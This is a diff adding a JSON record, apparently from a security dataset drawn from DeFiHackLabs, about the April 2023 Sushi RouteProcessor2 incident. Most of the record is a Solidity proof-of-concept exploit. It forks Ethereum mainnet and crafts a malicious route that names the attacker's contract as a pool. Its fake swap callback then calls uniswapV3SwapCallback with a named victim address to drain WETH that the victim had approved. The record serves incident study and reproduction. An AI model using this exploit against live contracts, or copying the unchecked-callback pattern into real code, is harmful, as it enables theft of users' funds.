@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230401_sushirouter",
+  "slug": "sushirouter_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Sushi_Router",
+  "attack_date": "2023-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Sushi_Router - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/peckshield/status/1644907207530774530\n// https://twitter.com/SlowMist_Team/status/1644936375924584449\n// https://twitter.com/AnciliaInc/status/1644925421006520320\n// @TX\n// https://library.dedaub.com/ethereum/tx/0x04b166e7b4ab5105a8e9c85f08f6346de1c66368687215b0e0b58d6e5002bc32\n// @Summary\n// Sushi RouteProcessor2 does not check user input `route` carefully.\n\ninterface IUniswapV3Pool {\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external returns (int256 amount0, int256 amount1);\n}\n\ninterface IRouteProcessor2 {\n    function processRoute(\n        address tokenIn,\n        uint256 amountIn,\n        address tokenOut,\n        uint256 amountOutMin,\n        address to,\n        bytes memory route\n    ) external payable returns (uint256 amountOut);\n\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external;\n\n    function tridentCLSwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external;\n}\n//original route 0x01514910771af9ca656af840dff83e8264ecf986ca01000001f9a001d5b2c7c5e45693b41fcf931b94e680cac4000000000000000000000000000000000000000000\n// my route      0x01514910771af9ca656af840dff83e8264ecf986ca010000017fa9385be102ac3eac297483dd6233d62b3e1496000000000000000000000000000000000000000000\n\ncontract SushiExp is Test, IUniswapV3Pool {\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IERC20 LINK = IERC20(0x514910771AF9Ca656af840dff83E8264EcF986CA);\n    address victim = 0x31d3243CfB54B34Fc9C73e1CB1137124bD6B13E1;\n    IRouteProcessor2 processor = IRouteProcessor2(0x044b75f554b886A065b9567891e45c79542d7357);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 17_007_841);\n\n        cheats.label(address(WETH), \"WETH\");\n        cheats.label(address(LINK), \"LINK\");\n    }\n\n    function testExp() external {\n        uint8 commandCode = 1;\n        uint8 num = 1;\n        uint16 share = 0;\n        uint8 poolType = 1;\n        address pool = address(this);\n        uint8 zeroForOne = 0;\n        address recipient = address(0);\n        bytes memory route =\n            abi.encodePacked(commandCode, address(LINK), num, share, poolType, pool, zeroForOne, recipient);\n        console.log(\"WETH balance before attack: %d\\n\", WETH.balanceOf(address(this)));\n\n        processor.processRoute(\n            0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE, //native token\n            0,\n            0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE,\n            0,\n            0x0000000000000000000000000000000000000000,\n            route\n        );\n\n        console.log(\"WETH balance after  attack: %d\\n\", WETH.balanceOf(address(this)));\n    }\n\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external returns (int256 amount0, int256 amount1) {\n        amount0 = 0;\n        amount1 = 0;\n        bytes memory malicious_data = abi.encode(address(WETH), victim);\n        processor.uniswapV3SwapCallback(100 * 10 ** 18, 0, malicious_data);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-04/Sushi_Router_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/AnciliaInc/status/1644925421006520320",
+      "https://library.dedaub.com/ethereum/tx/0x04b166e7b4ab5105a8e9c85f08f6346de1c66368687215b0e0b58d6e5002bc32",
+      "https://twitter.com/peckshield/status/1644907207530774530",
+      "https://twitter.com/SlowMist_Team/status/1644936375924584449"
+    ]
+  }
+}
